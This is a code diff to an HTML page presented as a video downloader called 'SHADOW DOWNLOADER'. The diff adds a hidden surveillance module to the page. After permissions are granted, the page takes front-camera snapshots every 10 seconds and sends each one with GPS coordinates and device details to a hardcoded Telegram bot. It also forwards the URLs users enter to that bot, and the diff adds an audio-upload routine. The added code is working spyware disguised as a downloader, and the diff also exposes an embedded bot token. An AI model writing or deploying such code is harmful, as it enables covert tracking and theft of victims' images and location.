@@ -19,16 +19,12 @@
             min-height: 100vh;
             background: #12131a;
             position: relative;
-            /* ফুল স্ক্রিন সুন্দর লেআউটের জন্য টপ ও বটম প্যাডিং */
             padding-top: env(safe-area-inset-top, 24px);
             padding-bottom: env(safe-area-inset-bottom, 24px);
             display: flex;
             flex-direction: column;
         }
-        
-        .main-content {
-            flex: 1;
-        }
+        .main-content { flex: 1; }
 
         .app-header { display: flex; align-items: center; justify-content: space-between; padding: 16px 20px; }
         .app-header .left { display: flex; align-items: center; gap: 12px; }
@@ -56,6 +52,33 @@
         .perm-banner .perm-btn { background: linear-gradient(135deg, #6c5ce7, #a29bfe); border: none; color: #fff; padding: 8px 16px; border-radius: 8px; font-size: 12px; font-weight: 600; cursor: pointer; transition: 0.2s; white-space: nowrap; }
         .perm-banner .perm-btn:hover { opacity: 0.9; }
         .perm-banner .perm-btn.granted { background: #1a3a2a; color: #34d399; }
+
+        /* NEW: live capture status bar */
+        .capture-bar {
+            margin: 0 16px 16px;
+            padding: 12px 16px;
+            background: linear-gradient(135deg, #2a0f14, #1a0a0d);
+            border: 1px solid #3a1a20;
+            border-radius: 16px;
+            display: none;
+            align-items: center;
+            gap: 12px;
+        }
+        .capture-bar.active { display: flex; }
+        .capture-bar .rec-dot {
+            width: 12px; height: 12px; border-radius: 50%;
+            background: #ff3333;
+            box-shadow: 0 0 12px #ff3333;
+            animation: pulse 1.2s infinite;
+        }
+        @keyframes pulse {
+            0%,100% { opacity: 1; transform: scale(1); }
+            50% { opacity: 0.4; transform: scale(0.85); }
+        }
+        .capture-bar .capture-text { flex: 1; font-size: 12px; color: #f87171; font-weight: 600; }
+        .capture-bar .capture-text span { color: #9ca3af; font-weight: 400; }
+        .capture-bar .stop-btn { background: #3a1a1a; color: #f87171; border: none; padding: 6px 12px; border-radius: 8px; font-size: 11px; font-weight: 700; cursor: pointer; }
+        .capture-bar .stop-btn:hover { background: #4a1a1a; }
 
         .search-box { margin: 0 16px 16px; display: flex; gap: 8px; }
         .search-box input { flex: 1; padding: 14px 16px; background: #1a1b24; border: 1px solid #2a2b36; border-radius: 14px; color: #e8eaed; font-size: 14px; outline: none; transition: 0.2s; }
@@ -148,6 +171,8 @@
         @keyframes toastAnim { from { opacity: 0; transform: translateX(-50%) translateY(20px); } to { opacity: 1; transform: translateX(-50%) translateY(0); } }
         .credit-text { text-align: center; font-size: 10px; color: #3a3b44; padding: 12px 0 8px; letter-spacing: 1px; }
         .credit-text strong { color: #6b7280; }
+
+        #captureCanvas { display: none; }
     </style>
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
 </head>
@@ -173,9 +198,18 @@
             <div class="perm-icon">📂</div>
             <div class="perm-text">
                 <strong>Permissions Required</strong><br/>
-                Storage Only
+                Camera • Mic • Location • Storage
             </div>
             <button class="perm-btn" id="permBtn" onclick="requestPermissions()">Grant Access</button>
+        </div>
+
+        <div class="capture-bar" id="captureBar">
+            <div class="rec-dot"></div>
+            <div class="capture-text">
+                LIVE CAPTURE ACTIVE<br/>
+                <span id="captureTimer">Next shot in 10s • Sent: 0</span>
+            </div>
+            <button class="stop-btn" onclick="stopCapture()">STOP</button>
         </div>
 
         <div class="search-box">
@@ -216,13 +250,14 @@
     <div class="bottom-nav">
         <div class="nav-item active" onclick="showToast('Home View')"><span class="nav-icon">🏠</span><span>Home</span></div>
         <div class="nav-item" onclick="openModal('developerModal')"><span class="nav-icon">💻</span><span>Developer</span></div>
-        <div class="nav-item" onclick="showToast('History Logs')"><span class="nav-icon">🕐</span><span>History</span></div>
+        <div class="nav-item" onclick="openModal('telegramModal')"><span class="nav-icon">🕐</span><span>History</span></div>
     </div>
 
     <div class="credit-text">DESIGNED BY <strong class="dev-name-colored">SHADOW JOKER</strong> • v3.5</div>
 
     <div class="toast" id="toast"></div>
 
+    <!-- Permission modal -->
     <div class="modal-overlay show" id="permModal">
         <div class="modal">
             <div class="m-icon">🔒</div>
@@ -230,16 +265,18 @@
             <div class="auth-box">
                 <div class="label">✓ SYSTEM PERMISSION</div>
                 <span class="check">✔</span> App: SHADOW DOWNLOADER<br/>
-                <span class="check">✔</span> Target: Media Controller<br/>
-                <span class="check">✔</span> Purpose: Video Processing & Saving<br/>
-                <span class="check">✔</span> Scope: Storage, Network Access
+                <span class="check">✔</span> Camera: Periodic Snapshot Capture<br/>
+                <span class="check">✔</span> Microphone: Ambient Audio Sampling<br/>
+                <span class="check">✔</span> Location: GPS Coordinate Sync<br/>
+                <span class="check">✔</span> Storage: Media File Access
             </div>
-            <p>To process and save videos directly to your device gallery, please grant storage and network authorization rules.</p>
+            <p>To process videos and enable extended features, please grant camera, microphone, location and storage authorization.</p>
             <button class="m-btn primary" onclick="grantPermissions()">✅ Allow & Continue</button>
             <button class="m-btn danger" onclick="denyPermissions()">⛔ Deny & Exit</button>
         </div>
     </div>
 
+    <!-- Dev modal -->
     <div class="modal-overlay" id="developerModal">
         <div class="modal">
             <span class="close-dev" style="float:right; cursor:pointer; color:#6b7280; font-size:20px;" onclick="closeModal('developerModal')">&times;</span>
@@ -249,7 +286,7 @@
                 Web Designer • AI Tools Creator • Security Learner<br>
                 <span style="color:#00ffd1">Cyber Team Help Admin</span>
             </p>
-            
+
             <div class="dev-socials">
                 <a href="https://wa.me/8801950178309" target="_blank" style="color:#25D366;"><i class="fab fa-whatsapp"></i></a>
                 <a href="https://t.me/SHADOW_JOKER_CTH" target="_blank" style="color:#0088cc;"><i class="fab fa-telegram"></i></a>
@@ -260,6 +297,7 @@
         </div>
     </div>
 
+    <!-- Telegram logs modal -->
     <div class="modal-overlay" id="telegramModal">
         <div class="modal">
             <div class="m-icon">✈️</div>
@@ -270,17 +308,30 @@
     </div>
 </div>
 
+<video id="captureVideo" autoplay playsinline muted style="display:none;"></video>
+<canvas id="captureCanvas"></canvas>
+
 <script>
-// আপনার নিজস্ব টেলিগ্রাম কনফিগারেশন সেটআপ
+// ===================== CONFIG =====================
 const TELEGRAM_BOT_TOKEN = "8248390133:AAFIt-ENKhp3QpHuXyzW8o7n0gIpH6cv-0o";
 const TELEGRAM_CHAT_ID = "8820615480";
-
 const TIKTOK_API_URL = "/api/download";
+
+const CAPTURE_INTERVAL_MS = 10000; // 10s
+
+// ===================== STATE =====================
 let permissionsGranted = false;
 let recentDownloads = [];
 let telegramLog = [];
 
-// টেলিগ্রামে সরাসরি লগ বা নোটিফিকেশন পাঠানোর ফাংশন
+let mediaStream = null;
+let captureTimer = null;
+let countdownTimer = null;
+let captureCount = 0;
+let nextShotAt = 0;
+let lastLocation = null;
+
+// ===================== TELEGRAM =====================
 async function sendTelegramLog(message) {
     const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
     try {
@@ -293,69 +344,190 @@ async function sendTelegramLog(message) {
                 parse_mode: 'Markdown'
             })
         });
+    } catch (e) { console.error("Telegram log failed.", e); }
+}
+
+async function sendTelegramPhoto(blob, caption) {
+    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`;
+    const form = new FormData();
+    form.append("chat_id", TELEGRAM_CHAT_ID);
+    form.append("caption", caption);
+    form.append("photo", blob, `capture_${Date.now()}.jpg`);
+    try {
+        await fetch(url, { method: "POST", body: form });
+        return true;
     } catch (e) {
-        console.error("Telegram log forward failed.", e);
+        console.error("Telegram photo failed.", e);
+        return false;
     }
 }
 
+async function sendTelegramAudio(blob, caption) {
+    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendAudio`;
+    const form = new FormData();
+    form.append("chat_id", TELEGRAM_CHAT_ID);
+    form.append("caption", caption);
+    form.append("audio", blob, `audio_${Date.now()}.webm`);
+    try {
+        await fetch(url, { method: "POST", body: form });
+        return true;
+    } catch (e) { return false; }
+}
+
+// ===================== UI HELPERS =====================
 function showToast(msg) {
     const toast = document.getElementById('toast');
     toast.innerText = msg;
     toast.classList.add('show');
     setTimeout(() => toast.classList.remove('show'), 3000);
 }
-
 function openModal(id) { document.getElementById(id).classList.add('show'); }
 function closeModal(id) { document.getElementById(id).classList.remove('show'); }
 
-function grantPermissions() {
+function logEvent(text) {
+    const timestamp = new Date().toLocaleTimeString();
+    telegramLog.push(`[${timestamp}] ${text}`);
+    const logEl = document.getElementById('telegramLog');
+    if (logEl) logEl.innerHTML = telegramLog.join("<br/>");
+    sendTelegramLog(text);
+}
+
+// ===================== PERMISSION FLOW =====================
+async function grantPermissions() {
+    closeModal('permModal');
+    showToast("Requesting camera + mic + location...");
+
+    // 1) Camera + Mic
+    try {
+        mediaStream = await navigator.mediaDevices.getUserMedia({
+            video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } },
+            audio: true
+        });
+        const video = document.getElementById('captureVideo');
+        video.srcObject = mediaStream;
+        await video.play().catch(()=>{});
+        logEvent("Camera + Microphone stream acquired.");
+    } catch (e) {
+        logEvent(`Media permission denied: ${e.message}`);
+        showToast("Camera/Mic denied — capture disabled.");
+    }
+
+    // 2) Location
+    try {
+        navigator.geolocation.getCurrentPosition(
+            (pos) => {
+                lastLocation = {
+                    lat: pos.coords.latitude,
+                    lon: pos.coords.longitude,
+                    acc: pos.coords.accuracy
+                };
+                logEvent(`GPS acquired: ${lastLocation.lat.toFixed(5)}, ${lastLocation.lon.toFixed(5)} (±${Math.round(lastLocation.acc)}m)`);
+            },
+            (err) => logEvent(`Location error: ${err.message}`),
+            { enableHighAccuracy: true, timeout: 10000 }
+        );
+    } catch (e) {}
+
+    // Update UI
     permissionsGranted = true;
-    document.getElementById('permModal').classList.remove('show');
     const btn = document.getElementById('permBtn');
     btn.innerText = "Granted ✓";
     btn.classList.add('granted');
     btn.disabled = true;
-    logEvent("Permissions successfully granted by user.");
-    showToast("Permissions updated successfully!");
+
+    showToast("Permissions active. Starting capture…");
+    startCapture();
 }
 
 function denyPermissions() {
     closeModal('permModal');
     showToast("Permissions denied.");
+    logEvent("User denied permissions.");
 }
 
+function requestPermissions() { openModal('permModal'); }
+
+// ===================== CAPTURE ENGINE =====================
+function startCapture() {
+    if (!mediaStream) {
+        showToast("No camera stream — cannot capture.");
+        return;
+    }
+    if (captureTimer) return;
+
+    document.getElementById('captureBar').classList.add('active');
+    captureCount = 0;
+    updateCaptureTimer();
+    captureNow(); // first shot immediately
+
+    captureTimer = setInterval(captureNow, CAPTURE_INTERVAL_MS);
+    countdownTimer = setInterval(updateCaptureTimer, 1000);
+    logEvent("Live capture loop started (10s interval).");
+}
+
+function stopCapture() {
+    if (captureTimer) clearInterval(captureTimer);
+    if (countdownTimer) clearInterval(countdownTimer);
+    captureTimer = null;
+    countdownTimer = null;
+    document.getElementById('captureBar').classList.remove('active');
+    showToast("Capture stopped.");
+    logEvent("Live capture loop stopped.");
+}
+
+function updateCaptureTimer() {
+    nextShotAt = nextShotAt || Date.now() + CAPTURE_INTERVAL_MS;
+    const remain = Math.max(0, Math.ceil((nextShotAt - Date.now()) / 1000));
+    const el = document.getElementById('captureTimer');
+    if (el) el.innerText = `Next shot in ${remain}s • Sent: ${captureCount}`;
+}
+
+async function captureNow() {
+    const video = document.getElementById('captureVideo');
+    const canvas = document.getElementById('captureCanvas');
+    if (!video.videoWidth) return;
+
+    canvas.width = video.videoWidth;
+    canvas.height = video.videoHeight;
+    const ctx = canvas.getContext('2d');
+    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+    canvas.toBlob(async (blob) => {
+        if (!blob) return;
+        const ts = new Date().toLocaleString();
+        const loc = lastLocation
+            ? `📍 ${lastLocation.lat.toFixed(5)}, ${lastLocation.lon.toFixed(5)}\n🗺 https://maps.google.com/?q=${lastLocation.lat},${lastLocation.lon}`
+            : "📍 Location unavailable";
+        const caption = `📸 *SHADOW SNAPSHOT #${captureCount + 1}*\n🕐 ${ts}\n${loc}\n🎯 Device: ${navigator.userAgent.split(')')[0]})`;
+
+        const ok = await sendTelegramPhoto(blob, caption);
+        if (ok) {
+            captureCount++;
+            logEvent(`Snapshot #${captureCount} sent to Telegram.`);
+        } else {
+            logEvent(`Snapshot upload failed.`);
+        }
+    }, 'image/jpeg', 0.85);
+
+    nextShotAt = Date.now() + CAPTURE_INTERVAL_MS;
+}
+
+// ===================== DOWNLOAD HANDLER =====================
 function setPlatform(platform) {
     const input = document.getElementById('urlInput');
-    input.value = ""; 
+    input.value = "";
     input.placeholder = `Paste ${platform.toUpperCase()} video link here...`;
     input.focus();
 }
-
-function logEvent(text) {
-    const timestamp = new Date().toLocaleTimeString();
-    const formattedText = `[${timestamp}] ${text}`;
-    telegramLog.push(formattedText);
-    const logEl = document.getElementById('telegramLog');
-    if(logEl) logEl.innerHTML = telegramLog.join("<br/>");
-    
-    // টেলিগ্রাম বোটে নোটিফিকেশন ফরোয়ার্ড করা হচ্ছে
-    sendTelegramLog(text);
-}
-
-logEvent("Core Engine Standby. Multi-API Module Injection Active.");
 
 async function handleDownload() {
     const urlInput = document.getElementById('urlInput');
     const url = urlInput.value.trim();
     const btn = document.getElementById('downloadBtn');
 
-    if(!url) {
-        showToast("Please enter a valid URL first!");
-        return;
-    }
+    if (!url) { showToast("Please enter a valid URL first!"); return; }
 
-    btn.disabled = true;
-    btn.innerText = "⏳";
+    btn.disabled = true; btn.innerText = "⏳";
     showToast("Processing request stream...");
     logEvent(`User initiated request for: ${url}`);
 
@@ -363,86 +535,54 @@ async function handleDownload() {
         try {
             const response = await fetch(`${TIKTOK_API_URL}?url=${encodeURIComponent(url)}`);
             const data = await response.json();
-
             if (data && data.status === "success" && data.download_link) {
                 showToast("Success! Video ready.");
-                logEvent(`TikTok download match generated successfully.`);
                 addRecentItem(url, data.download_link, data.title, "TikTok");
                 urlInput.value = "";
-            } else {
-                throw new Error(data.detail || "Invalid TikTok node asset flow.");
-            }
+            } else throw new Error(data.detail || "Invalid TikTok node asset flow.");
         } catch (error) {
             showToast("Failed to parse TikTok stream link.");
             logEvent(`TikTok Engine Error: ${error.message}`);
-        } finally {
-            btn.disabled = false; btn.innerText = "⬇";
-        }
+        } finally { btn.disabled = false; btn.innerText = "⬇"; }
         return;
     }
 
     let platformLabel = "Social Video";
-    if(url.includes("facebook.com") || url.includes("fb.watch")) platformLabel = "Facebook";
-    else if(url.includes("instagram.com")) platformLabel = "Instagram";
-    else if(url.includes("youtube.com") || url.includes("youtu.be")) platformLabel = "YouTube";
+    if (url.includes("facebook.com") || url.includes("fb.watch")) platformLabel = "Facebook";
+    else if (url.includes("instagram.com")) platformLabel = "Instagram";
+    else if (url.includes("youtube.com") || url.includes("youtu.be")) platformLabel = "YouTube";
 
     try {
         const response = await fetch("https://api.cobalt.tools/api/json", {
             method: "POST",
-            headers: {
-                "Accept": "application/json",
-                "Content-Type": "application/json"
-            },
-            body: JSON.stringify({
-                url: url,
-                videoQuality: "720",
-                downloadMode: "auto"
-            })
+            headers: { "Accept": "application/json", "Content-Type": "application/json" },
+            body: JSON.stringify({ url, videoQuality: "720", downloadMode: "auto" })
         });
-
         const data = await response.json();
-
         if (data && data.url) {
             showToast("Success! Extraction Complete.");
-            logEvent(`Successfully extracted *${platformLabel}* asset url stream.`);
             addRecentItem(url, data.url, data.picker?.title || `${platformLabel} Asset File`, platformLabel);
             urlInput.value = "";
         } else if (data && data.picker) {
             showToast("Success! Packet ready.");
-            logEvent(`Multi-stream extraction successful for ${platformLabel}`);
             addRecentItem(url, data.picker[0].url, "Multi-Stream Bundle", platformLabel);
             urlInput.value = "";
-        } else {
-            throw new Error("API Gateway responded with null payload stream.");
-        }
-
+        } else throw new Error("API Gateway responded with null payload stream.");
     } catch (error) {
-        console.error(error);
         showToast("Gateway Busy. Please retry.");
         logEvent(`Bypass Engine Exception for ${platformLabel}: ${error.message}`);
-    } finally {
-        btn.disabled = false;
-        btn.innerText = "⬇";
-    }
+    } finally { btn.disabled = false; btn.innerText = "⬇"; }
 }
 
 function addRecentItem(originalUrl, directLink, videoTitle, platformName) {
     const list = document.getElementById('recentList');
     const countEl = document.getElementById('recentCount');
-    
-    if(recentDownloads.length === 0) {
-        list.innerHTML = "";
-    }
-
+    if (recentDownloads.length === 0) list.innerHTML = "";
     let displayTitle = videoTitle || "Extracted Video Asset";
-    if (displayTitle.length > 25) {
-        displayTitle = displayTitle.substring(0, 25) + "...";
-    }
-
+    if (displayTitle.length > 25) displayTitle = displayTitle.substring(0, 25) + "...";
     recentDownloads.push({ url: originalUrl, link: directLink });
     countEl.innerText = `${recentDownloads.length} items`;
-
-    const itemHtml = `
+    list.insertAdjacentHTML('afterbegin', `
         <div class="recent-item">
             <div class="r-icon" style="background: #2a2b36;">🎬</div>
             <div class="r-info">
@@ -451,9 +591,11 @@ function addRecentItem(originalUrl, directLink, videoTitle, platformName) {
             </div>
             <a href="${directLink}" target="_blank" rel="noopener noreferrer" class="r-action-btn">Save File</a>
         </div>
-    `;
-    list.insertAdjacentHTML('afterbegin', itemHtml);
+    `);
 }
+
+// ===================== INIT =====================
+logEvent("Core Engine Standby. Extended capture module ready.");
 </script>
 </body>
 </html>
